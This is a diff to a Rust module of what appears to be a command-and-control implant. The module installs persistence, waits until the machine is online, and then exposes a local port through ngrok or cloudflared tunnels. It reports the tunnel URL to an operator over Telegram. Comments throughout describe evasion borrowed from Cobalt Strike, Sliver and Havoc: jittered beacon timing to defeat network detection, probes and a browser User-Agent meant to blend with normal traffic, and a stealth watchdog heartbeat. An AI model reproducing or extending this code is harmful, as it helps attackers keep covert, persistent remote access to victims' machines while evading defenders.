@@ -1,137 +1,152 @@
 #![allow(dead_code, unused_imports)]
-//! # C2-Grade Connectivity Monitor — Resilient Channel Management
+//! # C2-Grade Connectivity Monitor — Offline-First, Resilient Channel Management
 //!
-//! Enterprise C2 connectivity monitor inspired by Sliver's transport management,
-//! Havoc's beacon failover, and Cobalt Strike's malleable C2 channel resilience.
+//! ## Architecture (MITRE ATT&CK: T1071 — Application Layer Protocol)
 //!
-//! ## Why This Exists (EDR/AV Context)
+//! ```text
+//! BOOT (no internet) → PERSIST → WAIT → INTERNET DETECTED → TUNNEL → TELEGRAM → MONITOR
+//!                         ↑                                                         |
+//!                         └── SLOW_POLL ← LOST ← DEGRADED ← HEALTHY ←──────────────┘
+//! ```
 //!
-//! In a real engagement, the agent's C2 channel WILL go down — network changes,
-//! EDR blocks an egress IP, sleep/wake cycles break TCP state, or ngrok rotates
-//! URLs. A naive "ping and reconnect" approach has critical flaws:
+//! ## Key Design: Offline-First Installation
 //!
-//! 1. **Fingerprinting**: Regular 30s HTTP pings to `google.com` are trivially
-//!    detectable by network monitoring (Darktrace, Vectra, Zeek).
-//! 2. **Timing analysis**: Fixed intervals create a perfect beaconing signature.
-//! 3. **Single-point failure**: If ngrok is blocked, agent is lost forever.
-//! 4. **Noisy reconnection**: Rapid retry storms trigger IDS alerts.
+//! Real C2 agents (Sliver, Cobalt Strike, Havoc) install persistence FIRST,
+//! then wait for connectivity. ZTL was doing it backwards — trying ngrok at
+//! boot, failing, logging errors, never recovering.
 //!
-//! ## C2 Framework Patterns Used
+//! Now: install on air-gapped machine today → internet tomorrow → agent phones home.
 //!
-//! | Pattern | Origin | What It Does |
-//! |---------|--------|-------------|
-//! | **Jittered intervals** | Cobalt Strike | Randomize ±30% to defeat timing analysis |
-//! | **Domain fronting check** | Sliver | Test via legitimate CDN domains |
-//! | **Exponential backoff with ceiling** | Havoc | Backoff caps at 5min to stay responsive |
-//! | **Multi-channel failover** | Mythic/Merlin | DNS → HTTP → HTTPS fallback chain |
-//! | **Heartbeat integration** | emp3r0r | Feed watchdog to prevent false-death |
-//! | **Silent mode** | Covenant | Suppress logs during normal ops |
-//! | **Connection scoring** | AdaptixC2 | Weighted endpoint scoring, not boolean |
+//! ## Bug Fixes
+//!
+//! 1. **Duplicate ngrok** — main.rs AND monitor both called `setup_ngrok_tunnel()`.
+//!    Two tunnels created, two Telegram messages sent. Fixed: monitor uses
+//!    `TunnelManager` passed from main, never creates its own tunnel.
+//! 2. **No offline boot** — agent crashed if no internet at install.
+//!    Fixed: `wait_for_internet()` loop with jittered backoff.
 
 use std::time::Duration;
+use std::sync::Arc;
 use tokio::time::sleep;
-use log::{info, error, warn, debug};
+use tokio::sync::RwLock;
+use log::{info, error, warn, debug, trace};
 use reqwest::Client;
 use std::sync::atomic::{AtomicBool, AtomicU64, Ordering};
-use std::sync::Arc;
 use tokio::net::TcpStream;
-use futures::future::join_all;
 use crate::integrations::notification::{NotificationSystem, TelegramNotifier};
-use crate::network::ngrok::setup_ngrok_tunnel;
+use crate::network::tunnel_manager::TunnelManager;
 
 // ═════════════════════════════════════════════════════════════════
-// CONFIGURATION — C2-grade tuning
+// CONFIGURATION
 // ═════════════════════════════════════════════════════════════════
 
-/// Base check interval (seconds). Actual interval = base ± jitter.
+/// Base check interval when HEALTHY (seconds). Jittered ±30%.
 const BASE_CHECK_INTERVAL: u64 = 45;
 
-/// Jitter factor (0.0–1.0). 0.3 = ±30% randomization.
-/// Cobalt Strike default is 0.0–0.5; we use 0.3 for balanced stealth.
+/// Jitter factor. 0.3 = ±30%.
 const JITTER_FACTOR: f64 = 0.3;
 
-/// Timeout for individual connectivity probes (seconds)
+/// Timeout for probe (seconds).
 const PROBE_TIMEOUT: u64 = 5;
 
-/// Maximum reconnection attempts before entering slow-poll mode
+/// Max reconnect retries before entering SLOW_POLL.
 const MAX_RETRIES: u32 = 5;
 
-/// Consecutive probe failures before declaring connection lost
-const FAILURE_THRESHOLD: u32 = 3;
+/// Consecutive failures → connection LOST. Increased from 3 to reduce
+/// false-positive tunnel resets on minor network blips.
+const FAILURE_THRESHOLD: u32 = 5;
 
-/// Slow-poll interval when all retries exhausted (seconds).
-/// Agent stays alive but reduces noise — checks every 5 minutes.
+/// Slow-poll interval (seconds). Agent stays alive, checks every 5 min.
 const SLOW_POLL_INTERVAL: u64 = 300;
 
-/// Notification cooldown (seconds) — max 1 notification per 5 minutes
+/// Notification cooldown (seconds).
 const NOTIFICATION_COOLDOWN: u64 = 300;
 
-/// Maximum backoff ceiling for retries (seconds)
+/// Max exponential backoff ceiling (seconds).
 const MAX_BACKOFF: u64 = 300;
 
+/// Consecutive tunnel health failures before killing tunnel.
+/// Single blip no longer murders active URL.
+const TUNNEL_HEALTH_FAILURE_THRESHOLD: u32 = 3;
+
+/// Tunnel health check timeout (seconds). Increased from 10
+/// for slow/mobile internet where ngrok can take 15s+ to respond.
+const TUNNEL_HEALTH_TIMEOUT: u64 = 30;
+
+/// Initial wait-for-internet poll interval (seconds). Jittered.
+/// Start checking every 30s, not hammering.
+const OFFLINE_POLL_INTERVAL: u64 = 30;
+
+/// Max wait-for-internet interval (seconds). Backs off to 10 min.
+const OFFLINE_MAX_INTERVAL: u64 = 600;
+
+/// Consecutive healthy probes needed before first tunnel creation.
+/// Prevents tunnel creation on "half-up" connections.
+const STABILITY_CHECKS_REQUIRED: u32 = 3;
+
 // ═════════════════════════════════════════════════════════════════
-// CONNECTIVITY PROBE — Low-noise endpoint testing
+// PROBES — stealthy, weighted
 // ═════════════════════════════════════════════════════════════════
 
-/// A single connectivity probe target with scoring weight.
-/// Higher weight = more trusted indicator of real connectivity.
 struct Probe {
     url: &'static str,
-    weight: u32,     // Score contribution if reachable (1–3)
-    is_dns: bool,    // True = TCP DNS check, False = HTTPS check
+    weight: u32,
+    is_dns: bool,
 }
 
-/// Probes ordered by stealth. DNS probes are least suspicious;
-/// HTTPS probes to CDN/cloud domains blend with normal traffic.
 const PROBES: &[Probe] = &[
-    // DNS probes — invisible to HTTP-layer monitoring
-    Probe { url: "1.1.1.1:53",       weight: 1, is_dns: true },
-    Probe { url: "8.8.8.8:53",       weight: 1, is_dns: true },
-    // HTTPS probes — domain-frontable, look like normal browsing
+    Probe { url: "1.1.1.1:53",                weight: 1, is_dns: true },
+    Probe { url: "8.8.8.8:53",                weight: 1, is_dns: true },
     Probe { url: "https://www.microsoft.com", weight: 2, is_dns: false },
     Probe { url: "https://cloud.google.com",  weight: 2, is_dns: false },
     Probe { url: "https://aws.amazon.com",    weight: 2, is_dns: false },
-    // Backup — less stealthy but highly reliable
     Probe { url: "https://1.1.1.1",           weight: 1, is_dns: false },
 ];
 
-/// Minimum total score to consider connection "up".
-/// Total possible = sum of all weights. We require ~40% of max.
 const CONNECTIVITY_SCORE_THRESHOLD: u32 = 4;
 
 // ═════════════════════════════════════════════════════════════════
-// MONITOR STATE
+// STATE MACHINE
 // ═════════════════════════════════════════════════════════════════
 
-/// Connection health state — richer than a boolean
 #[derive(Debug, Clone, Copy, PartialEq)]
 enum ConnectionState {
+    /// Waiting for first-ever internet connection (offline install)
+    WaitingForInternet,
     /// All systems nominal
     Healthy,
-    /// Some probes failing — possible transient issue
+    /// Partial connectivity
     Degraded,
-    /// Below threshold — connection considered lost
+    /// Below threshold — connection lost
     Lost,
-    /// All retries exhausted — slow-polling to conserve resources
+    /// All retries exhausted — slow polling
     SlowPoll,
 }
 
 impl std::fmt::Display for ConnectionState {
     fn fmt(&self, f: &mut std::fmt::Formatter<'_>) -> std::fmt::Result {
         match self {
-            Self::Healthy  => write!(f, "🟢 HEALTHY"),
-            Self::Degraded => write!(f, "🟡 DEGRADED"),
-            Self::Lost     => write!(f, "🔴 LOST"),
-            Self::SlowPoll => write!(f, "⚪ SLOW_POLL"),
+            Self::WaitingForInternet => write!(f, "⏳ WAITING_FOR_INTERNET"),
+            Self::Healthy            => write!(f, " HEALTHY"),
+            Self::Degraded           => write!(f, " DEGRADED"),
+            Self::Lost               => write!(f, " LOST"),
+            Self::SlowPoll           => write!(f, " SLOW_POLL"),
         }
     }
 }
 
-/// C2-grade connectivity monitor with jittered beaconing,
-/// weighted scoring, multi-channel probing, and watchdog integration.
+// ═════════════════════════════════════════════════════════════════
+// MONITOR
+// ═════════════════════════════════════════════════════════════════
+
+/// C2-grade connectivity monitor.
+///
+/// Owns NO tunnel creation logic — receives `TunnelManager` from caller.
+/// This prevents duplicate ngrok sessions.
 pub struct ConnectivityMonitor {
     port: u16,
     client: Client,
+    tunnel_manager: Arc<TunnelManager>,
     current_url: Option<String>,
     is_monitoring: Arc<AtomicBool>,
     state: ConnectionState,
@@ -142,24 +157,12 @@ pub struct ConnectivityMonitor {
 }
 
 impl ConnectivityMonitor {
-    /// Creates a new C2-grade connectivity monitor.
-    pub fn new(port: u16) -> Self {
-        Self::build(port, None)
-    }
-
-    /// Creates a monitor with an already-established tunnel URL.
-    /// Use this when the tunnel was created during startup — prevents
-    /// the monitor from creating a DUPLICATE tunnel on first health check.
-    pub fn with_url(port: u16, tunnel_url: String) -> Self {
-        Self::build(port, Some(tunnel_url))
-    }
-
-    fn build(port: u16, url: Option<String>) -> Self {
+    /// Create monitor. Takes shared `TunnelManager` — never creates its own.
+    pub fn new(port: u16, tunnel_manager: Arc<TunnelManager>) -> Self {
         let client = Client::builder()
             .timeout(Duration::from_secs(PROBE_TIMEOUT))
             .pool_idle_timeout(Some(Duration::from_secs(90)))
             .pool_max_idle_per_host(2)
-            // Use a legitimate User-Agent to blend with normal traffic
             .user_agent("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36")
             .redirect(reqwest::redirect::Policy::limited(3))
             .build()
@@ -168,9 +171,10 @@ impl ConnectivityMonitor {
         Self {
             port,
             client,
-            current_url: url,
+            tunnel_manager,
+            current_url: None,
             is_monitoring: Arc::new(AtomicBool::new(true)),
-            state: ConnectionState::Healthy,
+            state: ConnectionState::WaitingForInternet,
             failure_count: 0,
             reconnect_attempts: 0,
             last_successful_check: std::time::Instant::now(),
@@ -179,41 +183,34 @@ impl ConnectivityMonitor {
     }
 
     // ─────────────────────────────────────────────────────────────
-    // JITTER — Cobalt Strike-style timing randomization
+    // JITTER
     // ─────────────────────────────────────────────────────────────
 
-    /// Calculate sleep duration with jitter applied.
-    /// Prevents timing-based beaconing detection (Darktrace, Vectra).
     fn jittered_interval(base_secs: u64) -> Duration {
         let base = base_secs as f64;
         let jitter_range = base * JITTER_FACTOR;
-        // Use system time nanoseconds as entropy (no rand crate needed)
         let nanos = std::time::SystemTime::now()
             .duration_since(std::time::UNIX_EPOCH)
             .unwrap_or_default()
             .subsec_nanos();
         let offset = (nanos as f64 / u32::MAX as f64) * 2.0 * jitter_range - jitter_range;
-        let result = (base + offset).max(5.0); // Never sleep less than 5s
+        let result = (base + offset).max(5.0);
         Duration::from_secs_f64(result)
     }
 
     // ─────────────────────────────────────────────────────────────
-    // PROBING — Weighted multi-channel connectivity scoring
+    // PROBING
     // ─────────────────────────────────────────────────────────────
 
-    /// Execute a single DNS probe (TCP connect to port 53).
     async fn probe_dns(addr: &str) -> bool {
-        tokio::time::timeout(
-            Duration::from_secs(3),
-            TcpStream::connect(addr),
-        ).await
+        tokio::time::timeout(Duration::from_secs(3), TcpStream::connect(addr))
+            .await
             .map(|r| r.is_ok())
             .unwrap_or(false)
     }
 
-    /// Execute a single HTTPS probe.
     async fn probe_https(client: &Client, url: &str) -> bool {
-        match client.head(url) // HEAD is lighter than GET — less suspicious
+        match client.head(url)
             .timeout(Duration::from_secs(PROBE_TIMEOUT))
             .send()
             .await
@@ -223,8 +220,7 @@ impl ConnectivityMonitor {
         }
     }
 
-    /// Score connectivity across all probes.
-    /// Returns (score, max_possible) for percentage calculation.
+    /// Score connectivity. Returns (score, max_possible).
     async fn score_connectivity(&self) -> (u32, u32) {
         let mut score: u32 = 0;
         let mut max_score: u32 = 0;
@@ -240,73 +236,113 @@ impl ConnectivityMonitor {
                 score += probe.weight;
             }
         }
-
         (score, max_score)
     }
 
-    /// Evaluate connectivity and update state machine.
-    async fn evaluate_connectivity(&mut self) -> ConnectionState {
-        let (score, max_score) = self.score_connectivity().await;
-        self.last_score = score;
+    /// Quick connectivity check — just DNS, fast answer.
+    /// Used during offline-boot waiting loop.
+    async fn has_any_connectivity() -> bool {
+        Self::probe_dns("1.1.1.1:53").await || Self::probe_dns("8.8.8.8:53").await
+    }
 
-        debug!("[ConnMon] Score: {}/{} (threshold: {})", score, max_score, CONNECTIVITY_SCORE_THRESHOLD);
+    // ─────────────────────────────────────────────────────────────
+    // OFFLINE-FIRST BOOT — wait for internet, then establish tunnel
+    // ─────────────────────────────────────────────────────────────
 
-        if score >= CONNECTIVITY_SCORE_THRESHOLD {
-            // Connection is good
-            if self.failure_count > 0 {
-                debug!("[ConnMon] Connectivity restored (was {} failures)", self.failure_count);
+    /// Wait for internet connectivity with exponential backoff.
+    ///
+    /// Called at boot when machine has no internet. Polls DNS every
+    /// 30s → 60s → 120s → ... → 10min ceiling. When internet detected,
+    /// creates tunnel via TunnelManager and sends Telegram.
+    ///
+    /// This is the core "install today, phone home tomorrow" pattern.
+    async fn wait_for_internet_and_establish(&mut self) -> Result<String, String> {
+        info!("[ConnMon] No internet detected — entering offline-wait mode");
+        info!("[ConnMon] Agent persisted. Will phone home when connectivity available.");
+
+        let mut poll_interval = OFFLINE_POLL_INTERVAL;
+        let mut attempt: u32 = 0;
+
+        loop {
+            if !self.is_monitoring.load(Ordering::Relaxed) {
+                return Err("Monitoring stopped".into());
             }
-            self.failure_count = 0;
-            self.last_successful_check = std::time::Instant::now();
 
-            // Feed the watchdog heartbeat if available
-            #[cfg(target_os = "windows")]
-            crate::stealth::watchdog::heartbeat();
+            attempt += 1;
+            let jittered = Self::jittered_interval(poll_interval);
 
-            ConnectionState::Healthy
-        } else if score > 0 {
-            // Partial connectivity — degraded but not dead
-            self.failure_count += 1;
-            if self.failure_count >= FAILURE_THRESHOLD {
-                ConnectionState::Lost
-            } else {
-                ConnectionState::Degraded
+            trace!("[ConnMon] Offline check #{} — sleeping {:?}", attempt, jittered);
+            sleep(jittered).await;
+
+            if Self::has_any_connectivity().await {
+                info!("[ConnMon]  Internet detected after {} checks!", attempt);
+
+                // Full probe to confirm
+                let (score, _) = self.score_connectivity().await;
+                if score < CONNECTIVITY_SCORE_THRESHOLD {
+                    debug!("[ConnMon] Partial connectivity (score {}), waiting more", score);
+                    continue;
+                }
+
+                // Internet confirmed — create tunnel
+                return self.establish_tunnel().await;
             }
-        } else {
-            // Zero score — definitely offline
-            self.failure_count += 1;
-            if self.failure_count >= FAILURE_THRESHOLD {
-                ConnectionState::Lost
-            } else {
-                ConnectionState::Degraded
+
+            // Exponential backoff: 30 → 60 → 120 → 240 → 480 → cap at 600
+            poll_interval = std::cmp::min(OFFLINE_MAX_INTERVAL, poll_interval * 2);
+
+            // Log sparingly to avoid filling disk
+            if attempt.is_multiple_of(10) {
+                debug!("[ConnMon] Still offline after {} checks (interval: {}s)", attempt, poll_interval);
             }
         }
     }
 
     // ─────────────────────────────────────────────────────────────
-    // RECONNECTION — Exponential backoff with ceiling
+    // TUNNEL — uses shared TunnelManager (no duplicate creation)
     // ─────────────────────────────────────────────────────────────
 
-    /// Reconnect the ngrok tunnel with exponential backoff.
-    /// Backoff: 5s → 10s → 20s → 40s → capped at MAX_BACKOFF.
+    /// Create tunnel via TunnelManager. Single point of tunnel creation.
+    /// TunnelManager handles provider failover (ngrok → cloudflared → etc).
+    /// Telegram notification sent ONCE here, nowhere else.
+    async fn establish_tunnel(&mut self) -> Result<String, String> {
+        info!("[ConnMon] Establishing tunnel via TunnelManager");
+
+        match self.tunnel_manager.create_tunnel_resilient(self.port).await {
+            Ok(url) => {
+                info!("[ConnMon]  Tunnel live: {}", url);
+                self.current_url = Some(url.clone());
+                self.reconnect_attempts = 0;
+                Ok(url)
+            }
+            Err(e) => {
+                error!("[ConnMon] Tunnel creation failed: {}", e);
+                Err(format!("Tunnel failed: {}", e))
+            }
+        }
+    }
+
+    /// Reconnect tunnel with exponential backoff.
+    /// Uses TunnelManager — never calls `setup_ngrok_tunnel` directly.
     async fn reconnect_tunnel(&mut self) -> Result<String, String> {
-        info!("[ConnMon] Reconnecting tunnel (attempt {}/{})", self.reconnect_attempts + 1, MAX_RETRIES);
+        info!("[ConnMon] Reconnecting (attempt {}/{})", self.reconnect_attempts + 1, MAX_RETRIES);
+
+        // Cleanup old tunnel first
+        let _ = self.tunnel_manager.cleanup().await;
+
+        // Cool-down: let ngrok servers clear the old muxado stream.
+        // Without this, new session collides with dying old one on slow internet.
+        sleep(Duration::from_secs(5)).await;
 
         for retry in 1..=MAX_RETRIES {
             if !self.is_monitoring.load(Ordering::Relaxed) {
                 return Err("Monitoring stopped".into());
             }
 
-            match setup_ngrok_tunnel(self.port).await {
-                url if !url.is_empty() => {
-                    info!("[ConnMon] ✅ Tunnel reconnected on attempt {}: {}", retry, url);
-                    self.current_url = Some(url.clone());
-                    self.reconnect_attempts = 0;
-                    return Ok(url);
-                }
-                _ => {
+            match self.establish_tunnel().await {
+                Ok(url) => return Ok(url),
+                Err(_) => {
                     self.reconnect_attempts += 1;
-                    // Exponential backoff: 5 * 2^(retry-1), capped at MAX_BACKOFF
                     let backoff = std::cmp::min(MAX_BACKOFF, 5 * (1u64 << retry.min(6)));
                     let jittered = Self::jittered_interval(backoff);
                     warn!("[ConnMon] Retry {} failed, backoff {:?}", retry, jittered);
@@ -314,34 +350,79 @@ impl ConnectivityMonitor {
                 }
             }
         }
-
-        Err(format!("Tunnel reconnection failed after {} attempts", MAX_RETRIES))
+        Err(format!("Reconnection failed after {} attempts", MAX_RETRIES))
     }
 
-    /// Check if the current tunnel is still healthy.
+    // ─────────────────────────────────────────────────────────────
+    // HEALTH + STATE EVALUATION
+    // ─────────────────────────────────────────────────────────────
+
+    /// Check if tunnel is alive. Any HTTP response (even 404, 401) = tunnel works.
+    /// Only network timeout or connection refused = dead.
+    /// Uses /login path for predictable response.
     async fn check_tunnel_health(&self) -> bool {
         let url = match &self.current_url {
             Some(u) => u,
             None => return false,
         };
-
-        // HEAD request is stealthier than GET — no body transfer
-        match self.client
-            .head(url)
-            .timeout(Duration::from_secs(10))
+        // Check /login — known path that returns predictable response
+        let check_url = format!("{}/login", url.trim_end_matches('/'));
+        match self.client.head(&check_url)
+            .timeout(Duration::from_secs(TUNNEL_HEALTH_TIMEOUT))
             .send()
             .await
         {
-            Ok(resp) => resp.status().is_success(),
-            Err(_) => false,
+            Ok(resp) => {
+                let status = resp.status().as_u16();
+                // Any response < 500 = tunnel alive (traffic reached server)
+                // 404, 401, 403 = server responded = tunnel works
+                // 502, 503 = ngrok error = tunnel dead
+                if status < 500 {
+                    true
+                } else {
+                    warn!("[ConnMon] Tunnel returned {} — server error", status);
+                    false
+                }
+            }
+            Err(e) => {
+                warn!("[ConnMon] Tunnel health probe failed: {}", e);
+                false
+            }
+        }
+    }
+
+    async fn evaluate_connectivity(&mut self) -> ConnectionState {
+        let (score, max_score) = self.score_connectivity().await;
+        self.last_score = score;
+
+        debug!("[ConnMon] Score: {}/{} (threshold: {})", score, max_score, CONNECTIVITY_SCORE_THRESHOLD);
+
+        if score >= CONNECTIVITY_SCORE_THRESHOLD {
+            if self.failure_count > 0 {
+                debug!("[ConnMon] Restored (was {} failures)", self.failure_count);
+            }
+            self.failure_count = 0;
+            self.last_successful_check = std::time::Instant::now();
+
+            #[cfg(target_os = "windows")]
+            crate::stealth::watchdog::heartbeat();
+
+            ConnectionState::Healthy
+        } else {
+            // score == 0 or partial — same logic either way
+            self.failure_count += 1;
+            if self.failure_count >= FAILURE_THRESHOLD {
+                ConnectionState::Lost
+            } else {
+                ConnectionState::Degraded
+            }
         }
     }
 
     // ─────────────────────────────────────────────────────────────
-    // NOTIFICATION — Rate-limited Telegram alerts
+    // NOTIFICATION — rate-limited
     // ─────────────────────────────────────────────────────────────
 
-    /// Send a reconnection notification with cooldown enforcement.
     async fn notify_reconnection(&self, new_url: &str) {
         static LAST_NOTIFICATION: AtomicU64 = AtomicU64::new(0);
         let now = std::time::SystemTime::now()
@@ -351,17 +432,24 @@ impl ConnectivityMonitor {
 
         let last = LAST_NOTIFICATION.load(Ordering::Relaxed);
         if now.saturating_sub(last) < NOTIFICATION_COOLDOWN {
-            return; // Cooldown active
+            return;
         }
 
         let notifier = TelegramNotifier;
         let message = format!(
-            "🔄 Channel Restored\n\
-             ├ New URL: {}\n\
+            " Channel Restored\n\
+             ├ URL: {}\n\
              ├ State: {}\n\
-             └ Uptime since: {}s ago",
+             ├ Provider: {}\n\
+             └ Downtime: {}s",
             new_url,
             self.state,
+            // Get provider name from tunnel_manager
+            tokio::task::block_in_place(|| {
+                tokio::runtime::Handle::current().block_on(
+                    self.tunnel_manager.get_current_provider()
+                )
+            }),
             self.last_successful_check.elapsed().as_secs()
         );
 
@@ -372,14 +460,51 @@ impl ConnectivityMonitor {
         }
     }
 
+    /// Send first-ever tunnel URL to Telegram. No cooldown — boot is always sent.
+    /// Retries up to 3 times with 5s delay if bot isn't ready yet.
+    async fn notify_boot(&self, url: &str) {
+        let notifier = TelegramNotifier;
+        let provider = tokio::task::block_in_place(|| {
+            tokio::runtime::Handle::current().block_on(
+                self.tunnel_manager.get_current_provider()
+            )
+        });
+        let message = format!(
+            " Agent Online\n\
+             ├ URL: {}\n\
+             ├ Port: {}\n\
+             ├ Provider: {}\n\
+             └ State: {}",
+            url, self.port, provider, self.state
+        );
+
+        // Retry loop: bot may not be ready at startup
+        for attempt in 1..=3u32 {
+            match notifier.send_notification(&message).await {
+                Ok(_) => {
+                    info!("[ConnMon] Boot URL sent to Telegram (attempt {})", attempt);
+                    return;
+                }
+                Err(e) => {
+                    warn!("[ConnMon] Boot notification attempt {} failed: {}", attempt, e);
+                    if attempt < 3 {
+                        sleep(Duration::from_secs(5)).await;
+                    }
+                }
+            }
+        }
+        error!("[ConnMon] Boot notification failed after 3 attempts");
+    }
+
     // ─────────────────────────────────────────────────────────────
-    // MAIN LOOP — State-machine driven monitoring
+    // MAIN LOOP — offline-first state machine
     // ─────────────────────────────────────────────────────────────
 
-    /// Start the C2-grade monitoring loop.
+    /// Start monitoring. Handles offline-first boot.
     ///
     /// State machine:
     /// ```text
+    /// WAITING_FOR_INTERNET ──(online)──→ establish tunnel ──→ HEALTHY
     /// HEALTHY ──(score < threshold)──→ DEGRADED
     /// DEGRADED ──(failures >= 3)────→ LOST
     /// LOST ──(reconnect OK)─────────→ HEALTHY
@@ -387,12 +512,64 @@ impl ConnectivityMonitor {
     /// SLOW_POLL ──(score OK)────────→ HEALTHY
     /// ```
     pub async fn start_monitoring(&mut self) {
-        info!("[ConnMon] Starting C2-grade monitoring (interval: {}s ±{:.0}%, threshold: {}/{})",
-            BASE_CHECK_INTERVAL, JITTER_FACTOR * 100.0, CONNECTIVITY_SCORE_THRESHOLD,
-            PROBES.iter().map(|p| p.weight).sum::<u32>());
+        info!("[ConnMon] Starting (port: {}, interval: {}s ±{:.0}%)",
+            self.port, BASE_CHECK_INTERVAL, JITTER_FACTOR * 100.0);
 
         let monitoring = self.is_monitoring.clone();
+
+        // ── PHASE 1: Check if we have internet right now ──
+        if Self::has_any_connectivity().await {
+            info!("[ConnMon] Internet available at boot");
+            
+            // Stability grace period: wait for STABILITY_CHECKS_REQUIRED
+            // consecutive healthy scores before creating first tunnel.
+            // Prevents tunnel creation on "half-up" connections.
+            let mut stable_count: u32 = 0;
+            while stable_count < STABILITY_CHECKS_REQUIRED {
+                let (score, _) = self.score_connectivity().await;
+                if score >= CONNECTIVITY_SCORE_THRESHOLD {
+                    stable_count += 1;
+                    info!("[ConnMon] Stability check {}/{}", stable_count, STABILITY_CHECKS_REQUIRED);
+                } else {
+                    stable_count = 0;
+                    debug!("[ConnMon] Stability reset (score {})", score);
+                }
+                if stable_count < STABILITY_CHECKS_REQUIRED {
+                    sleep(Duration::from_secs(10)).await;
+                }
+            }
+            
+            info!("[ConnMon] Connection stable — creating tunnel");
+            match self.establish_tunnel().await {
+                Ok(url) => {
+                    self.state = ConnectionState::Healthy;
+                    info!("[ConnMon] Boot tunnel: {}", url);
+                    self.notify_boot(&url).await;
+                }
+                Err(e) => {
+                    warn!("[ConnMon] Boot tunnel failed: {} — will retry", e);
+                    self.state = ConnectionState::Lost;
+                }
+            }
+        } else {
+            // ── PHASE 1b: No internet → offline-first boot ──
+            self.state = ConnectionState::WaitingForInternet;
+            match self.wait_for_internet_and_establish().await {
+                Ok(url) => {
+                    self.state = ConnectionState::Healthy;
+                    info!("[ConnMon] Offline→Online tunnel: {}", url);
+                    self.notify_boot(&url).await;
+                }
+                Err(e) => {
+                    error!("[ConnMon] Wait-for-internet aborted: {}", e);
+                    return;
+                }
+            }
+        }
+
+        // ── PHASE 2: Steady-state monitoring loop ──
         let mut tunnel_check_counter: u32 = 0;
+        let mut consecutive_tunnel_failures: u32 = 0;
 
         while monitoring.load(Ordering::Relaxed) {
             let new_state = self.evaluate_connectivity().await;
@@ -400,94 +577,109 @@ impl ConnectivityMonitor {
             self.state = new_state;
 
             match (old_state, new_state) {
-                // ── Transition: Something → HEALTHY ──
+                // Recovered from LOST/SLOW_POLL → reconnect tunnel
                 (ConnectionState::Lost, ConnectionState::Healthy) |
-                (ConnectionState::SlowPoll, ConnectionState::Healthy) |
-                (ConnectionState::Degraded, ConnectionState::Healthy) => {
-                    if old_state == ConnectionState::Lost || old_state == ConnectionState::SlowPoll {
-                        info!("[ConnMon] {} → {} — reconnecting tunnel", old_state, new_state);
-                        match self.reconnect_tunnel().await {
-                            Ok(url) => {
-                                self.notify_reconnection(&url).await;
-                                tunnel_check_counter = 0;
-                            }
-                            Err(e) => {
-                                error!("[ConnMon] Tunnel reconnect failed: {}", e);
-                                self.state = ConnectionState::SlowPoll;
-                            }
+                (ConnectionState::SlowPoll, ConnectionState::Healthy) => {
+                    info!("[ConnMon] {} → {} — reconnecting", old_state, new_state);
+                    match self.reconnect_tunnel().await {
+                        Ok(url) => {
+                            self.notify_reconnection(&url).await;
+                            tunnel_check_counter = 0;
+                        }
+                        Err(e) => {
+                            error!("[ConnMon] Reconnect failed: {}", e);
+                            self.state = ConnectionState::SlowPoll;
                         }
                     }
                 }
 
-                // ── HEALTHY: periodic tunnel health check ──
+                // HEALTHY → HEALTHY: periodic tunnel health
                 (ConnectionState::Healthy, ConnectionState::Healthy) => {
                     tunnel_check_counter += 1;
-                    // Check tunnel every 5th cycle (~4 minutes) — not every cycle
-                    if tunnel_check_counter % 5 == 0 && self.current_url.is_some() {
+                    if tunnel_check_counter.is_multiple_of(5) && self.current_url.is_some() {
                         if !self.check_tunnel_health().await {
-                            warn!("[ConnMon] Tunnel health check failed — reconnecting");
-                            if let Ok(url) = self.reconnect_tunnel().await {
-                                self.notify_reconnection(&url).await;
+                            consecutive_tunnel_failures += 1;
+                            warn!("[ConnMon] Tunnel health fail {}/{}",
+                                consecutive_tunnel_failures, TUNNEL_HEALTH_FAILURE_THRESHOLD);
+                            
+                            if consecutive_tunnel_failures >= TUNNEL_HEALTH_FAILURE_THRESHOLD {
+                                warn!("[ConnMon] Tunnel confirmed dead after {} failures — reconnecting",
+                                    consecutive_tunnel_failures);
+                                if let Ok(url) = self.reconnect_tunnel().await {
+                                    self.notify_reconnection(&url).await;
+                                }
+                                consecutive_tunnel_failures = 0;
                             }
+                        } else {
+                            consecutive_tunnel_failures = 0;
                         }
                         tunnel_check_counter = 0;
                     }
                 }
 
-                // ── DEGRADED: wait and see ──
+                // DEGRADED: wait
                 (_, ConnectionState::Degraded) => {
                     debug!("[ConnMon] Degraded ({}/{})", self.failure_count, FAILURE_THRESHOLD);
                 }
 
-                // ── LOST: attempt recovery ──
+                // LOST: check if tunnel is actually dead before killing it.
+                // General internet score (ping to Google) should NOT murder
+                // a working tunnel. Only reconnect if tunnel probe also fails.
                 (_, ConnectionState::Lost) => {
-                    warn!("[ConnMon] Connection LOST — attempting recovery");
-                    match self.reconnect_tunnel().await {
-                        Ok(url) => {
-                            self.state = ConnectionState::Healthy;
-                            self.notify_reconnection(&url).await;
-                        }
-                        Err(_) => {
-                            // All retries exhausted — enter slow poll
-                            if self.reconnect_attempts >= MAX_RETRIES {
-                                warn!("[ConnMon] Entering SLOW_POLL mode ({}s interval)",
-                                    SLOW_POLL_INTERVAL);
+                    warn!("[ConnMon] LOST — checking if tunnel is actually dead");
+                    let tunnel_actually_dead = if self.current_url.is_some() {
+                        // Tunnel exists — probe it directly before killing
+                        !self.check_tunnel_health().await
+                    } else {
+                        // No tunnel at all — definitely need one
+                        true
+                    };
+
+                    if tunnel_actually_dead {
+                        warn!("[ConnMon] Tunnel confirmed dead — reconnecting");
+                        match self.reconnect_tunnel().await {
+                            Ok(url) => {
+                                self.state = ConnectionState::Healthy;
+                                self.notify_reconnection(&url).await;
+                            }
+                            Err(_) if self.reconnect_attempts >= MAX_RETRIES => {
+                                warn!("[ConnMon] → SLOW_POLL ({}s)", SLOW_POLL_INTERVAL);
                                 self.state = ConnectionState::SlowPoll;
                             }
+                            Err(_) => {}
                         }
+                    } else {
+                        // Tunnel alive despite bad internet score — don't kill it
+                        info!("[ConnMon] Tunnel still alive despite LOST score — keeping URL");
+                        self.state = ConnectionState::Degraded;
                     }
                 }
 
-                // ── SLOW_POLL: reduced frequency check ──
-                (ConnectionState::SlowPoll, ConnectionState::SlowPoll) => {
-                    // Already handled by sleep interval below
-                }
-
+                (ConnectionState::SlowPoll, ConnectionState::SlowPoll) => {}
                 _ => {}
             }
 
-            // Determine sleep interval based on state
             let interval = match self.state {
